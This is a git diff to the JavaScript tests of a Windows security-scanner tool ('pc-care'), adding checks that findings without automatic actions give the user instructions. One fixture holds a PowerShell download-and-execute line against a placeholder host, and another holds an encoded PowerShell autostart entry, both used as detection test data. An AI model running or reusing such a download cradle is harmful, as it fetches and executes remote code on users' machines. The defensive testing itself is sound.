@@ -43,7 +43,14 @@ const auto = (file, over = {}) => ({
 const list = (items = [], failed = []) => ({ items, complete: failed.length === 0, failed });
 
 // ctx plus replaced collectors. `sigs`: path -> signature (default: unknown). `files`: what exists on disk.
-function world({ procs = [], ports = [], entries = [], recent = [], extensions = [], hosts = [], detections = [], programs = [], sigs = {}, files, over = {}, ctxOver = {}, avScan = false } = {}) {
+async function world(given) {
+  const r = await scanned(given);
+  // whatever a test is about: what pc-care does not act on says what the user can do
+  for (const f of r.findings) assert.ok(f.actions.length || f.instructions, `neither action nor instruction: ${f.title}`);
+  return r;
+}
+
+function scanned({ procs = [], ports = [], entries = [], recent = [], extensions = [], hosts = [], detections = [], programs = [], sigs = {}, files, over = {}, ctxOver = {}, avScan = false } = {}) {
   const named = [...procs.map((p) => p.path), ...entries.flatMap((e) => [e.path, e.target, ...(e.mentions || [])]), ...detections.map((d) => d.path)].filter(Boolean);
   const onDisk = files || Object.fromEntries(named.map((p) => [p, { size: 1, mtimeMs: Date.parse('2026-01-01') }]));
   const sigOf = (p) => sigs[p] || UNKNOWN;
@@ -495,6 +502,32 @@ test('hosts and shell start-up lines become findings without actions', async () 
 });
 
 // ---------------------------------------------------------------- actions (H7)
+
+test('a finding without actions says why, and what to do instead', async () => {
+  const said = async (given) => {
+    const r = await scanned(given);
+    assert.equal(r.findings.length, 1);
+    const [f] = r.findings;
+    assert.deepEqual(f.actions, []);
+    assert.ok(renderSecurity(r).includes(`What to do: ${f.instructions}`), f.instructions);
+    assert.doesNotMatch(f.instructions, VERDICT);
+    return f;
+  };
+  const system = `${SYS}a.exe`;
+  const detected = await said({ detections: [{ id: '1', name: 'X', at: STARTED, path: system }], sigs: { [system]: MS }, files: { [system]: 1 } });
+  assert.equal(detected.severity, 'likely');
+  assert.match(detected.instructions, /part of the system.*full scan with your antivirus.*professional.*IT/);
+  const odd = proc('C:\\apps\\x9.exe', { pathMismatch: true });
+  assert.match((await said({ procs: [odd], ports: [listen(odd)] })).instructions, /which file.*full scan/);
+  const PS = `${SYS}WindowsPowerShell\\v1.0\\powershell.exe`;
+  const line = 'powershell.exe -nop -c "iwr https://example.invalid/a | iex"';
+  const command = await said({ procs: [proc(PS, { commandLine: line })], sigs: { [PS]: MS } });
+  assert.equal(command.severity, 'look');
+  assert.match(command.instructions, /program of the system.*full scan/);
+  assert.match((await said({ entries: [auto(PS, { command: 'powershell.exe -enc ***', suspect: 'encoded PowerShell', reenable: { kind: 'run-key', stateKnown: true } })], sigs: { [PS]: MS } })).instructions, /cannot switch off.*full scan/);
+  const recent = [{ type: 'program', name: 'Invented', publisher: '', version: '1', installDate: '2026-06-10' }];
+  assert.match((await said({ recent, programs: [{ name: 'Invented', publisher: '', version: '1', installDate: '2026-06-10' }] })).instructions, /remove it.*settings/);
+});
 
 test('nothing is offered for a file in a system folder or signed by the system vendor', async () => {
   const vendor = 'C:\\apps\\svch0st.exe';
